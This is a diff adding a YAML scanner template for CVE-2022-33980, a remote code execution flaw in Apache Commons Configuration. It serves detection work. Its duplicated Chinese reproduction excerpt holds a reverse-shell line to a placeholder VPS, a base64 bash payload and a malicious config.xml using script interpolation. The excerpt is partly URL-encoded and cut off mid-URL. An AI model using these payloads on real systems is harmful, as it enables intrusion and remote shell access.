@@ -1,0 +1,125 @@
+Id:
+VulnIde: 'vuln-Tss-20018'
+Name: 'ApacheCommonsConfiguration远程命令执行漏洞CVE-2022-33980'
+CVEId: 'CVE-2022-33980'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/Url?url=http://your-vps-ip:8888/config.xml&data=path'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】ApacheCommonsConfiguration远程命令执行漏洞CVE-2022-33980
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EApache Commons Configuration 远程命令执行漏洞 CVE-2022-33980%3C/h1%3E
+  %3Ch1%3EApache Commons Configuration 远程命令执行漏洞 CVE-2022-33980%3C/h1%3E
+  %3Ch2%3E漏洞描述%3C/h2%3E
+  %3Cp%3EApache Commons Configuration 是 Apache 基金会下的一个开源项目组件。它提供了一种通用的方式，让 Java 开发者可以使用统一的接口读取不同类型的配置文件。%3C/p%3E
+  %3Cp%3E该漏洞是由于 Apache Commons Configuration 提供的 Configuration 变量解释功能存在缺陷，攻击者可利用该漏洞在特定情况下，构造恶意数据执行远程代码。%3C/p%3E
+  %3Ch2%3E漏洞影响%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E2.4 <= Apache Commons Configuration <=2.7
+  %3C/pre%3E
+  %3Ch2%3E漏洞复现%3C/h2%3E
+  %3Cp%3Ejava payload：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E# bash -i >& /dev/tcp/your-vps-ip/port 0>&1
+  bash -c {echo,<YOUR_PAYLOAD_HERE>}|{base64,-d}|{bash,-i}
+  %3C/pre%3E
+  %3Cp%3Econfig.xml：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E<?xml version="1.0" encoding="ISO-8859-1" ?>
+  <configuration>
+   <path>${script:js:java.lang.Runtime.getRuntime().exec("bash -c {echo,<YOUR_PAYLOAD_HERE>}|{base64,-d}|{bash,-i}")}</path>
+  </configuration>
+  %3C/pre%3E
+  %3Cp%3Evps 开启 8888 端口托管 config.xml：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Epython -m http.server 8888
+  %3C/pre%3E
+  %3Cp%3Epoc：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ehttp://vuln-ip/Url?url=http:
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-61248）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=161248
+  https://file.xsssql.com/ueditor/php/upload/image/20250524/1748102079253849.png
+  https://www.yuque.com/mstir/xinyue-wiki/93e56816c793177406c93bda331948bc
+  https://www.yuque.com/mstir/xinyue-wiki/93e56816c793177406c93bda331948bc%3C/a%3E%3C/p%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: ApacheCommonsConfiguration远程命令执行漏洞CVE-2022-33980
+    Description: |
+      【语料描述】ApacheCommonsConfiguration远程命令执行漏洞CVE-2022-33980
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EApache Commons Configuration 远程命令执行漏洞 CVE-2022-33980%3C/h1%3E
+      %3Ch1%3EApache Commons Configuration 远程命令执行漏洞 CVE-2022-33980%3C/h1%3E
+      %3Ch2%3E漏洞描述%3C/h2%3E
+      %3Cp%3EApache Commons Configuration 是 Apache 基金会下的一个开源项目组件。它提供了一种通用的方式，让 Java 开发者可以使用统一的接口读取不同类型的配置文件。%3C/p%3E
+      %3Cp%3E该漏洞是由于 Apache Commons Configuration 提供的 Configuration 变量解释功能存在缺陷，攻击者可利用该漏洞在特定情况下，构造恶意数据执行远程代码。%3C/p%3E
+      %3Ch2%3E漏洞影响%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E2.4 <= Apache Commons Configuration <=2.7
+      %3C/pre%3E
+      %3Ch2%3E漏洞复现%3C/h2%3E
+      %3Cp%3Ejava payload：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E# bash -i >& /dev/tcp/your-vps-ip/port 0>&1
+      bash -c {echo,<YOUR_PAYLOAD_HERE>}|{base64,-d}|{bash,-i}
+      %3C/pre%3E
+      %3Cp%3Econfig.xml：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E<?xml version="1.0" encoding="ISO-8859-1" ?>
+      <configuration>
+       <path>${script:js:java.lang.Runtime.getRuntime().exec("bash -c {echo,<YOUR_PAYLOAD_HERE>}|{base64,-d}|{bash,-i}")}</path>
+      </configuration>
+      %3C/pre%3E
+      %3Cp%3Evps 开启 8888 端口托管 config.xml：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Epython -m http.server 8888
+      %3C/pre%3E
+      %3Cp%3Epoc：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ehttp://vuln-ip/Url?url=http:
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-61248）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-61248)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-61248). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
